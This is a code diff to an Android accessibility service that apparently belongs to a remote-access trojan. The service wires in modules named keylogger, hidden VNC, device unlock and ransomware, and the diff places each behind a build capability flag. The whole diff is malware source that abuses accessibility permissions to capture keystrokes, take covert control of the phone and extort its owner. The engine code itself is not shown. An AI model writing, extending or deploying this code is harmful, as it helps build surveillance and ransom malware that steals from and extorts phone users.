@@ -6,6 +6,7 @@ import android.provider.Settings;
 import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 import com.fason.app.FasonApp;
+import com.fason.app.core.config.Capabilities;
 import com.fason.app.engine.Engines;
 import com.fason.app.engine.hvnc.HvncEngine;
 import com.fason.app.engine.keylogger.KeyloggerEngine;
@@ -23,9 +24,15 @@ public class FasonAccessibilityService extends AccessibilityService {
         instance = this;
         Engines engines = Engines.get();
         if (engines != null) {
-            engines.registerKeylogger(new KeyloggerEngine(this));
-            engines.registerHvnc(new HvncEngine(this));
-            engines.registerUnlock(new UnlockEngine(this));
+            if (Capabilities.enabled(Capabilities.KEYLOGGER)) {
+                engines.registerKeylogger(new KeyloggerEngine(this));
+            }
+            if (Capabilities.enabled(Capabilities.HVNC)) {
+                engines.registerHvnc(new HvncEngine(this));
+            }
+            if (Capabilities.enabled(Capabilities.UNLOCK)) {
+                engines.registerUnlock(new UnlockEngine(this));
+            }
         }
         Log.i(TAG, "Accessibility service connected");
     }
@@ -51,7 +58,8 @@ public class FasonAccessibilityService extends AccessibilityService {
                 HvncEngine hvnc = engines.hvnc();
                 if (hvnc != null) hvnc.onAccessibilityEvent(event);
             }
-            if (type == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            if (type == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                    && Capabilities.enabled(Capabilities.RANSOME)) {
                 RansomeA11y.handleEvent(event, this);
             }
         } finally {
